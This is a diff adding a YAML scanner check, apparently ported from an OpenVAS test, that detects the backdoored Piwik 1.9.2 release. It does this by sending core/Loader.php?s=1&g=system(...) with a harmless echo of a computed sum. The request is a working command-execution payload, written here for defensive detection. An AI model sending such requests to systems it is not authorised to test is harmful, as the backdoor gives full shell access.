@@ -1,0 +1,86 @@
+# Piwik 1.9.2 backdoored release — remote command execution through core/Loader.php
+#
+# The tampered Piwik 1.9.2 download (November 2012) contains a backdoor in core/Loader.php:
+# the query parameters s=1 and g=<php code> are passed to eval, so g=system('<command>') runs a
+# shell command with the web server's rights.
+#
+# Detection (QoD 97), per location (web root, /piwik):
+#   GET core/Loader.php?s=1&g=system('echo NOCTIS$((a+b))') with random a and b; the reply must
+#   contain NOCTIS<a+b>. The sum is only produced by the shell, so the literal request text (which
+#   a server could reflect) cannot match.
+# The command only prints a marker; nothing is written on the target.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_piwik_backdoor_11_12.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.103611, GPL-2.0-only). Improvement over the NASL: an arithmetic
+# marker instead of running `id`, and several install locations.
+uid: abfec763-1473-49dc-93cf-03d219c98c69
+name: "Piwik backdoored release remote command execution (core/Loader.php)"
+description: |
+  The tampered Piwik 1.9.2 package contains a backdoor in core/Loader.php that evaluates the g
+  query parameter as PHP code when s=1 is present, giving remote command execution to anyone who
+  can reach the site.
+
+  Under the usual locations (web root, /piwik), this check calls core/Loader.php?s=1 with a PHP
+  system() call that makes the shell print a marker followed by the sum of two random numbers,
+  and reports the vulnerability when the reply contains that sum. The command only prints text.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [piwik, backdoor, rce, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://piwik.org/blog/2012/11/security-report-piwik-org-webserver-hacked-for-a-few-hours-on-2012-11-26/"
+  # OpenVAS/Greenbone NASL 2012/gb_piwik_backdoor_11_12.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ sum: "" + (a + b),
+         path: "/core/Loader.php?s=1&g=system(%27echo%20NOCTIS%24%28%28" + a + "%2B" + b + "%29%29%27)" }
+    store_as: q
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {status: 0, body: null}
+    loop:
+      over: ["", "/piwik"]
+      var: pw_dir
+
+  - id: exec
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{pw_dir}}{{q.path}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: resp
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(resp.body) == "string" { resp.body } else { "" };
+      #{ ok: resp.status == 200 && stridx(b, "NOCTIS" + q.sum) >= 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Piwik backdoored release remote command execution (core/Loader.php)"
+        description: "core/Loader.php evaluated the g parameter as PHP and ran a shell command that printed a marker followed by a computed sum. The site runs the backdoored Piwik 1.9.2 package, so anyone can run commands on the server."
+        remediation: "Treat the server as compromised: reinstall Piwik from a clean official release, rotate secrets and review the system for further tampering."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "{{pw_dir}}/core/Loader.php?s=1&g=system(...) returned the computed marker NOCTIS{{q.sum}}"
+      stop: true
